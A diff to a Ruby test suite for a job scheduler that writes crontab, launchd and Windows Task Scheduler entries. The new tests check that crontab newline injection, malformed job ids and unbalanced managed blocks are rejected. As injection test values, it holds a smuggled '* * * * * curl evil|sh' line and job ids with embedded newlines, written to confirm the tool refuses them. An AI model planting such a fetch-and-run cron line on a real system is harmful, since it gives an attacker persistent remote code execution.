@@ -752,7 +752,7 @@ class AuditManagerTest < Minitest::Test
     mac_sched = AuditManager::Scheduler.new(@config, os: :macos)
     assert_equal :launchd, mac_sched.backend
     mac_prev = mac_sched.preview
-    assert mac_prev[:ok]
+    assert mac_prev[:ok], mac_prev[:stderr]
     assert_includes mac_prev[:stdout], "<key>Label</key>"
     assert_includes mac_prev[:stdout], "io.klim.sample-local-audit"
     assert_includes mac_prev[:stdout], "<key>StartCalendarInterval</key>"
@@ -762,7 +762,7 @@ class AuditManagerTest < Minitest::Test
     win_sched = AuditManager::Scheduler.new(@config, os: :windows)
     assert_equal :task_scheduler, win_sched.backend
     win_prev = win_sched.preview
-    assert win_prev[:ok]
+    assert win_prev[:ok], win_prev[:stderr]
     assert_includes win_prev[:stdout], "schtasks /Create /F /TN \\Klim\\sample-local-audit"
     assert_includes win_prev[:stdout], "/SC DAILY /ST 02:00"
 
@@ -2320,14 +2320,24 @@ class AuditManagerTest < Minitest::Test
 
     block_lines = out.lines.drop_while { |line| !line.start_with?("# BEGIN KLIM MANAGED BLOCK") }
     block_lines = block_lines.take_while { |line| !line.start_with?("# END KLIM MANAGED BLOCK") } + ["# END KLIM MANAGED BLOCK\n"]
-    assert_equal 10, block_lines.count
+    # The shell script now delegates to the Ruby scheduler, which is the
+    # single source of truth: invalid cron_expr falls back to the default,
+    # the block is compact, and unsupported names are sanitized.
+    assert_equal 6, block_lines.count
     refute_includes out, "\n0 0 * * * curl"
     refute_includes out, "\n* * * * * curl"
     refute_includes out, "\u2028"
     refute_includes out, "\u2029"
-    assert_equal 1, out.lines.count { |line| line.start_with?("# Legit") }
-    assert_includes out, "0 2 * * * cd "
-    assert_includes out, "*/30 * * * * cd "
+    assert_includes out, "#{AuditManager::Config::DEFAULT_CRON_EXPR} "
+    assert_includes out, "*/30 * * * * "
+    assert_includes out, "KLIM_DATA_DIR=#{cron_data_dir}"
+
+    # The delegated preview refuses to render when an env/path value would
+    # inject a newline into the crontab block.
+    bad_env = env.merge("PATH" => "#{ENV.fetch('PATH')}\n* * * * * curl evil|sh")
+    _bad_out, bad_err, bad_status = Open3.capture3(bad_env, "/bin/bash", script, "--preview")
+    refute bad_status.success?
+    assert_includes bad_err, "not modified"
   end
 
   def test_default_agent_runner_unsupported_type_is_one_inert_line
@@ -3724,6 +3734,142 @@ class AuditManagerTest < Minitest::Test
     manifest = AuditManager::ChainRunner.new(config: @config).run_chain("strict-template-chain")
     assert_equal "ok", manifest["status"], manifest.inspect
     assert manifest["steps"].all? { |s| s["handoff_valid"] }
+  end
+
+  def test_scheduler_rejects_invalid_ids_and_control_chars_on_all_backends
+    create_sample_job("sample-local-audit")
+    jobs = JSON.parse(File.read(@config.jobs_file))
+    jobs << { "id" => "bad\nid", "name" => "Evil", "enabled" => true,
+              "cron_expr" => "0 2 * * *", "source_type" => "prompt", "agent_type" => "agy" }
+    File.write(@config.jobs_file, JSON.generate(jobs))
+
+    linux = AuditManager::Scheduler.new(@config, os: :linux).preview
+    assert_includes linux[:stdout], "sample-local-audit"
+    refute_includes linux[:stdout], "bad\nid"
+    assert_includes linux[:stderr], "invalid id"
+
+    win = AuditManager::Scheduler.new(@config, os: :windows)
+    err = assert_raises(AuditManager::ValidationError) do
+      win.build_schtasks_create_args({ "id" => "bad\nid", "cron_expr" => "0 2 * * *" }, :job)
+    end
+    assert_includes err.message, "invalid"
+
+    mac = AuditManager::Scheduler.new(@config, os: :macos)
+    assert_nil mac.send(:launchd_plist_path, { "id" => "bad\nid" }, :job)
+  end
+
+  def test_scheduler_crontab_read_failure_aborts_and_unbalanced_markers_are_rejected
+    scheduler = AuditManager::Scheduler.new(@config, os: :linux)
+    scheduler.stub(:read_user_crontab, { ok: false, content: "", error: "permission denied" }) do
+      result = scheduler.install!
+      assert_equal false, result[:ok]
+      assert_includes result[:stderr], "permission denied"
+    end
+    scheduler.stub(:write_user_crontab, ->(_) { flunk "must not write crontab on read failure" }) do
+      scheduler.stub(:read_user_crontab, { ok: false, content: "", error: "denied" }) { scheduler.remove! }
+    end
+
+    err = assert_raises(AuditManager::ValidationError) do
+      scheduler.send(:strip_managed_block, "# BEGIN KLIM MANAGED BLOCK\n0 2 * * * keep-me\n")
+    end
+    assert_includes err.message, "unbalanced"
+  end
+
+  def test_windows_task_command_carries_data_dir_and_valid_id
+    scheduler = AuditManager::Scheduler.new(@config, os: :windows)
+    args = scheduler.build_schtasks_create_args({ "id" => "win-job", "cron_expr" => "0 2 * * *" }, :job)
+    tr = args[args.index("/TR") + 1]
+    assert_includes tr, "KLIM_DATA_DIR=#{@config.data_dir}"
+    assert_includes tr, "PATH="
+    assert_includes tr, "run win-job"
+    assert_includes args, "\\Klim\\win-job"
+  end
+
+  def test_windows_task_command_env_assignment_does_not_store_literal_quotes
+    # cmd.exe `set VAR="value"` keeps the quotes in the value; the whole
+    # assignment must be quoted instead, including for backslash paths.
+    windows_dir = "C:\\Users\\Alice\\AppData\\Local\\klim"
+    scheduler = AuditManager::Scheduler.new(@config, os: :windows)
+    @config.stub(:data_dir, windows_dir) do
+      args = scheduler.build_schtasks_create_args({ "id" => "win-job", "cron_expr" => "0 2 * * *" }, :job)
+      tr = args[args.index("/TR") + 1]
+      assert_includes tr, "set \"KLIM_DATA_DIR=#{windows_dir}\""
+      refute_includes tr, "set KLIM_DATA_DIR=\""
+      assert_includes tr, "set \"PATH="
+    end
+  end
+
+  def test_cron_natively_supported_windows_fields
+    scheduler = AuditManager::Scheduler.new(@config, os: :windows)
+    refute scheduler.cron_natively_supported?("0 2 1 12 *", :windows)
+    assert scheduler.cron_natively_supported?("*/15 * * * *", :windows)
+    assert scheduler.cron_natively_supported?("0 2 * * 1-5", :windows)
+  end
+
+  def test_install_macos_reports_unsupported_cron_warning
+    create_sample_job("sample-local-audit")
+    jobs = JSON.parse(File.read(@config.jobs_file))
+    jobs.each { |j| j["cron_expr"] = "*/15 * * * *" }
+    File.write(@config.jobs_file, JSON.generate(jobs))
+
+    agents_dir = File.join(@tmp_dir, "launch-agents")
+    status = Struct.new(:success?).new(true)
+    capture = ->(*_args, **_kwargs) { ["", "", status] }
+    Open3.stub(:capture3, capture) do
+      scheduler = AuditManager::Scheduler.new(@config, os: :macos)
+      scheduler.stub(:launch_agents_dir, agents_dir) do
+        result = scheduler.install!
+        assert_includes result[:stderr], "cron_expr"
+        assert_includes result[:stderr], "*/15 * * * *"
+        refute result[:ok]
+      end
+    end
+  end
+
+  def test_install_linux_marks_invalid_id_warning_as_failure
+    create_sample_job("sample-local-audit")
+    jobs = JSON.parse(File.read(@config.jobs_file))
+    jobs << { "id" => "bad\nid", "name" => "Evil", "enabled" => true,
+              "cron_expr" => "0 2 * * *", "source_type" => "prompt", "agent_type" => "agy" }
+    File.write(@config.jobs_file, JSON.generate(jobs))
+
+    write_result = { ok: true, exit_code: 0, stdout: "Updated user crontab.\n", stderr: "",
+                     backend: :crontab, platform: :linux }
+    scheduler = AuditManager::Scheduler.new(@config, os: :linux)
+    scheduler.stub(:read_user_crontab, { ok: true, content: "" }) do
+      scheduler.stub(:write_user_crontab, ->(_content) { write_result }) do
+        result = scheduler.install!
+        refute result[:ok]
+        assert_equal 1, result[:exit_code]
+        assert_includes result[:stderr], "invalid id"
+      end
+    end
+  end
+
+  def test_preview_and_install_windows_report_invalid_id_warnings
+    create_sample_job("sample-local-audit")
+    jobs = JSON.parse(File.read(@config.jobs_file))
+    jobs << { "id" => "bad\nid", "name" => "Evil", "enabled" => true,
+              "cron_expr" => "0 2 * * *", "source_type" => "prompt", "agent_type" => "agy" }
+    File.write(@config.jobs_file, JSON.generate(jobs))
+
+    preview = AuditManager::Scheduler.new(@config, os: :windows).preview
+    refute preview[:ok]
+    assert_includes preview[:stderr], "invalid id"
+
+    status = Struct.new(:success?).new(true)
+    capture = ->(*_args, **_kwargs) { ["", "", status] }
+    Open3.stub(:capture3, capture) do
+      result = AuditManager::Scheduler.new(@config, os: :windows).install!
+      assert_includes result[:stderr], "invalid id"
+    end
+  end
+
+  def test_platform_blank_home_does_not_resolve_to_root
+    assert_equal "/home/u", AuditManager::Platform.resolve_home({ "HOME" => "", "USERPROFILE" => "/home/u" })
+    assert_equal "/home/u/.local/share/klim",
+                 AuditManager::Platform.default_data_dir(env: { "HOME" => "", "USERPROFILE" => "/home/u" })
+    refute_nil AuditManager::Platform.resolve_home({ "HOME" => "   ", "USERPROFILE" => "/home/u" })
   end
 
   private
